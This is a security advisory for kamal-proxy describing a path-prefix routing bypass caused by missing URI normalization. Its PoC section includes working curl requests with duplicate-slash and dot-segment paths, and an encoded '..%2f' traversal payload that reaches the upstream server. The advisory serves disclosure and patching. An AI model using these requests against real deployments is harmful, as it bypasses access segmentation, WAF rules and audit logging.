@@ -1,0 +1,74 @@
+Kamal Proxy: Path‑based routing bypass
+
+### Summary
+kamal-proxy selects a backend service by matching the configured `--path-prefix` against the request path exactly as the client sent it. It performs no URI normalization first, and it forwards that same unnormalized path upstream. A request whose path contains empty segments (`//`) or dot segments (`.`, `..`, including percent-encoded forms such as `%2e%2e` in any case) can therefore be routed to a different service than the one its normalized path belongs to, and most upstream servers then normalize the path themselves.
+
+Separately, when `--strip-path-prefix` is in effect (the default when a path prefix is set), the prefix was removed from the decoded path and the result forwarded without its original encoding. Percent-encoded slashes in the rest of the path were turned into real ones, so `/<prefix>/..%2f..%2fx` reached the upstream as `/../../x`.
+
+### Affected configurations
+Only hosts that route by path prefix, that is, where at least one service is deployed with `--path-prefix` (Kamal: `proxy.path_prefix`). Services routed by host alone are not affected. The routing bypass additionally needs a second, broader service on the same host (for example one at `/`) that also serves the carved-out paths.
+
+### PoC
+
+1. Start a container with kamal-proxy and nginx
+```bash
+git clone https://github.com/basecamp/kamal-proxy && cd kamal-proxy
+docker build -t kamal-proxy .
+docker run --rm -it -p 8080:8080 --entrypoint bash kamal-proxy -c \
+  'apt-get update -qq && apt-get install -y -qq nginx curl && bash'
+```
+2. Create the two backends.
+```bash
+mkdir -p /srv/main/admin /srv/adminsvc
+echo 'MAIN APP -- must NOT be reachable through the /admin route' > /srv/main/admin/index.html
+echo 'HARDENED ADMIN SERVICE'                                     > /srv/adminsvc/index.html
+
+cat > /etc/nginx/sites-enabled/default <<'CFG'
+server { listen 3001; root /srv/main;     index index.html; location = /up { return 200 'ok'; } }
+server { listen 3000; root /srv/adminsvc; index index.html; location = /up { return 200 'ok'; } }
+CFG
+service nginx reload
+```
+3. Run the proxy and carve out `/admin`
+```bash
+HTTP_PORT=8080 kamal-proxy run & sleep 2
+kamal-proxy deploy main  --target 127.0.0.1:3001
+kamal-proxy deploy admin --target 127.0.0.1:3000 --path-prefix=/admin
+```
+4. Confirm the routing rule works
+```bash
+curl -s http://localhost:8080/admin/index.html
+HARDENED ADMIN SERVICE
+```
+5. Bypass it
+```bash
+# duplicate slash
+curl -s http://localhost:8080//admin/index.html
+MAIN APP -- must NOT be reachable through the /admin route
+
+# dot segment
+curl -s --path-as-is http://localhost:8080/./admin/index.html
+MAIN APP -- must NOT be reachable through the /admin route
+
+# dot-dot segment
+curl -s --path-as-is http://localhost:8080/anything/../admin/index.html
+MAIN APP -- must NOT be reachable through the /admin route
+```
+
+### Impact
+* Segmentation bypass. A URL space moved onto a separate, hardened or restricted service is still reachable on the service it was moved off, provided that service still exposes it.
+* Virtual patching bypass. Routing a prefix to a patched or stub backend is a common stopgap. The unpatched handler remains reachable.
+* Control-plane evasion. Rate limiting, WAF rules or audit logging attached to the dedicated backend are not applied to bypassed requests.
+* Upstream path traversal. Through the second mechanism, /<prefix>/..%2f..%2fx reaches the upstream as /../../x, giving a traversal primitive relative to the mount point against upstreams that do not normalize.
+
+### Patches
+Fixed in 0.10.1. On hosts that route by path prefix, kamal-proxy now resolves dot segments (plain and percent-encoded) and removes empty segments before choosing a service, and forwards that same cleaned path, so the upstream receives the path that was used to select it. Prefixes are compared segment by segment, so an encoded slash stays part of its segment, and stripping a prefix preserves the percent-encoding of the rest of the path. Hosts routed by host alone still pass paths through unchanged.
+
+Kamal users should set `proxy.run.version: v0.10.1` in their deploy configuration and run `kamal proxy reboot`, since Kamal otherwise boots its own default kamal-proxy version.
+
+### Workarounds
+There is no kamal-proxy setting that avoids this. Until upgrading, make sure the service behind a broader prefix does not itself serve the paths routed to another service, and that upstreams behind `--strip-path-prefix` reject or normalize paths containing `..`.
+
+### Related
+* [RFC 3986 §5.2.4](https://www.rfc-editor.org/rfc/rfc3986#section-5.2.4) - Remove Dot Segments
+* [CVE-2019-9901](https://nvd.nist.gov/vuln/detail/CVE-2019-9901) - Envoy: path not normalized before route matching, enabling access-control bypass. Same class; useful precedent for scoring and for the shape of the fix.
